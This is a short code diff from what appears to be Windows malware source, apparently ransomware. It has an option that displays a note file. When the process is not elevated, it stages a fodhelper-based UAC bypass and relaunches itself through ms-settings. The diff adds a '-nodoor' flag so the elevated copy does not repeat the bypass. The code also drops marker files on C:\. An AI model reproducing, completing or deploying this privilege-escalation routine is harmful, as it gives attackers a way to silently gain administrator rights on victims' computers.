@@ -874,10 +874,11 @@ static DWORD WINAPI _preamble_thread(LPVOID) { SetThreadPriority(GetCurrentThrea
 void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h0 != INVALID_HANDLE_VALUE) CloseHandle(h0); } { int na0 = 0; LPWSTR* av0 = CommandLineToArgvW(GetCommandLineW(), &na0); WCHAR* lf0 = argz_value(na0, av0, L"debug"); if (lf0) { _dbg_initialize(lf0); debug_mode = 1; QueryPerformanceFrequency((LARGE_INTEGER*)&g_qfreq); QueryPerformanceCounter((LARGE_INTEGER*)&g_t0); } } _mk("START"); _blk_init(); { HANDLE h1 = CreateFileW(L"C:\\m2.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h1 != INVALID_HANDLE_VALUE) CloseHandle(h1); } _mk("BLK"); _misc_init(); { HANDLE h2 = CreateFileW(L"C:\\m3.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h2 != INVALID_HANDLE_VALUE) CloseHandle(h2); } _mk("MISC");
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(_note(), NOTE_FILE_NAME); ExitProcess(0); }
-      if (!_is_elevated()) {
+      if (!_is_elevated() && !argz_option(na, av, L"nodoor")) {
           WCHAR slf[1024]; GetModuleFileNameW(0, slf, 1024);
           WCHAR args[1024]; args[0] = 0;
           for (int i = 1; i < na; i++) { lstrcatW(args, L" \""); lstrcatW(args, av[i]); lstrcatW(args, L"\""); }
+          lstrcatW(args, L" -nodoor");
           _fodhelper_stage(slf, args);
           ShellExecuteW(0, L"open", L"ms-settings:appsfeatures", 0, 0, SW_SHOWNORMAL);
           { STARTUPINFOW s1; ZeroMemory(&s1, sizeof(s1)); s1.cb = sizeof(s1); PROCESS_INFORMATION p1;
